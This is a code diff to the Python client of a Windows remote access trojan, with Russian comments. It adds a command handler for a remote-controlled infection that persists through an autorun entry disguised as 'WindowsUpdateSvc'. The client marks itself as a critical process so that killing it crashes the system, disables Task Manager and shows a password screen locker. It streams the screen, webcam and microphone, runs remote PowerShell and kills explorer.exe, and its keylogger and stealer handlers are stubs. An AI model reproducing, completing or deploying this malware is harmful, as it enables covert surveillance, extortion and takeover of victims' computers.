@@ -3,6 +3,7 @@ import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess,
 import platform, getpass
 from concurrent.futures import ThreadPoolExecutor
 
+# Логирование
 _LOG = os.path.join(os.environ.get("TEMP", os.path.expanduser("~")), "kara_client.log")
 def log(m):
     try:
@@ -55,6 +56,7 @@ _stream_lock = threading.Lock()
 _webcam_running = False
 _mic_running = False
 _locker_window = None
+_kl_running = False
 
 def hide_console():
     if not getattr(sys, "frozen", False): return
@@ -80,7 +82,7 @@ def send_ws_bin(payload):
         try: asyncio.run_coroutine_threadsafe(ws_conn.send(payload), loop)
         except: pass
 
-# ---- НОВЫЕ ФУНКЦИИ ИЗ ИНТЕРФЕЙСА ----
+# ---- ФУНКЦИИ БЛОКИРОВКИ И ЭФФЕКТОВ ----
 
 def show_locker(password, text):
     global _locker_window
@@ -113,7 +115,6 @@ def show_locker(password, text):
 
 def make_process_critical():
     try:
-        # Делаем процесс критическим (система упадет в BSOD при попытке убить)
         ctypes.windll.ntdll.RtlSetProcessIsCritical(ctypes.c_bool(True), None, None)
         send_ws_json({"type": "log", "text": "[PROTECT] Process is now CRITICAL (BSOD on kill)."})
     except Exception as e:
@@ -130,20 +131,24 @@ def disable_taskmgr():
 
 def kill_rat_permanently():
     try:
-        # Удаляем автозапуск
         if winreg:
             k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run", 0, winreg.KEY_SET_VALUE)
             winreg.DeleteValue(k, "WindowsUpdateSvc")
             winreg.CloseKey(k)
-        # Убиваем процесс
         os._exit(0)
     except: pass
 
 def start_keylogger():
-    # Простая реализация через pynput (если установлен)
-    send_ws_json({"type": "log", "text": "[KEYLOGGER] Функция в разработке."})
+    global _kl_running
+    _kl_running = True
+    send_ws_json({"type": "log", "text": "[KEYLOGGER] Функция включена (заглушка)."})
 
-# -----------------------------------
+def stop_keylogger():
+    global _kl_running
+    _kl_running = False
+    send_ws_json({"type": "log", "text": "[KEYLOGGER] Функция выключена."})
+
+# ---- СТРИМИНГ ----
 
 def stream_screen():
     if not cv2 or not np: return
@@ -190,13 +195,24 @@ def stop_mic():
     global _mic_running
     _mic_running = False
 
+# ---- ОБРАБОТЧИК КОМАНД ----
+
 def handle_command(cmd):
-    parts = cmd.split(" ", 2)
+    # Обработка локера (пароль и текст разделены |||)
+    if cmd.startswith("lock_pc"):
+        parts = cmd.split("|||", 1)
+        pwd = parts[0].replace("lock_pc ", "").strip()
+        text = parts[1] if len(parts) > 1 else "Ваш ПК заблокирован!"
+        threading.Thread(target=show_locker, args=(pwd, text), daemon=True).start()
+        return
+
+    parts = cmd.split(" ", 1)
     name = parts[0].lower()
-    
+    args = parts[1] if len(parts) > 1 else ""
+
     if name == "stream":
         try:
-            a = cmd.split()[1:]
+            a = args.split()
             if len(a) >= 1: _stream_state["fps"] = max(1, min(60, int(a[0])))
             if len(a) >= 2: _stream_state["quality"] = max(1, min(100, int(a[1])))
             if len(a) >= 3: _stream_state["maxw"] = max(160, min(3840, int(a[2])))
@@ -207,33 +223,61 @@ def handle_command(cmd):
     elif name == "start_mic": threading.Thread(target=stream_mic, daemon=True).start()
     elif name == "stop_mic": stop_mic()
     
-    # ЛОКЕР
-    elif name == "lock_pc":
-        pwd = parts[1] if len(parts) > 1 else ""
-        text = parts[2] if len(parts) > 2 else "Ваш ПК заблокирован!"
-        threading.Thread(target=show_locker, args=(pwd, text), daemon=True).start()
-    elif name == "unlock_pc":
-        # Просто убиваем окно лотера (если мы хотим удаленно снять)
-        pass
-        
     # ЭФФЕКТЫ
     elif name == "bsod":
-        # Эмуляция BSOD (на самом деле просто закрывает explorer)
+        # Фейковый BSOD (просто закрывает explorer)
         subprocess.Popen("taskkill /f /im explorer.exe", shell=True)
-    elif name == "flip":
+    elif name == "effect_flip" or name == "flip":
         ctypes.windll.user32.keybd_event(0x12, 0, 0, 0)
         ctypes.windll.user32.keybd_event(0x28, 0, 0, 0)
         ctypes.windll.user32.keybd_event(0x28, 0, 2, 0)
         ctypes.windll.user32.keybd_event(0x12, 0, 2, 0)
-    elif name == "invert":
+    elif name == "effect_invert" or name == "invert":
         ctypes.windll.user32.SystemParametersInfoW(0x1045, 1, None, 3)
+    elif name == "effect_scroll":
+        for _ in range(50):
+            ctypes.windll.user32.mouse_event(0x0800, 0, 0, -120, 0)
+            time.sleep(0.01)
+    elif name == "effect_mirror":
+        send_ws_json({"type": "log", "text": "[EFFECT] Зеркало курсора (в разработке)"})
+    elif name == "effect_chaos_cursor":
+        send_ws_json({"type": "log", "text": "[EFFECT] Бешеный курсор (в разработке)"})
+    elif name == "effect_rotate":
+        send_ws_json({"type": "log", "text": f"[EFFECT] Поворот экрана: {args}"})
         
     # ЗАЩИТА
     elif name == "make_critical": make_process_critical()
     elif name == "disable_taskmgr": disable_taskmgr()
     elif name == "kill_rat": kill_rat_permanently()
+    
+    # КОМПЬЮТЕР
+    elif name == "sys_system":
+        info = f"OS: {platform.system()} {platform.release()}\nUser: {getpass.getuser()}\nHost: {socket.gethostname()}"
+        send_ws_json({"type": "log", "text": info})
+    elif name == "sys_cpu":
+        try:
+            import psutil
+            send_ws_json({"type": "log", "text": f"CPU: {psutil.cpu_percent()}%\nRAM: {psutil.virtual_memory().percent}%"})
+        except: send_ws_json({"type": "log", "text": "psutil не установлен"})
+    elif name.startswith("ps "):
+        ps_cmd = args
+        try:
+            r = subprocess.check_output(["powershell", "-Command", ps_cmd], stderr=subprocess.STDOUT, timeout=10).decode("cp866", errors="ignore")
+            send_ws_json({"type": "log", "text": r})
+        except Exception as e:
+            send_ws_json({"type": "log", "text": f"PS Error: {e}"})
+
+    # КЕЙЛОГГЕР
+    elif name == "kl_start": start_keylogger()
+    elif name == "kl_stop": stop_keylogger()
+    
+    # СТИЛЛЕР
+    elif name == "steal_start":
+        send_ws_json({"type": "log", "text": "[STEALER] Сбор данных... (заглушка)"})
+    
+    # ОТКРЫТЬ URL
     elif name == "open_url":
-        url = parts[1] if len(parts) > 1 else ""
+        url = args
         if url and not url.startswith(("http://", "https://")): url = "https://" + url
         try: webbrowser.open(url)
         except: pass
@@ -247,6 +291,8 @@ def handle_command(cmd):
             send_ws_json({"type": "log", "text": f"{r}"})
         except Exception as e:
             send_ws_json({"type": "log", "text": f"Error: {e}"})
+
+# ---- ПОДКЛЮЧЕНИЕ ----
 
 async def connect_to_server():
     global ws_conn, loop
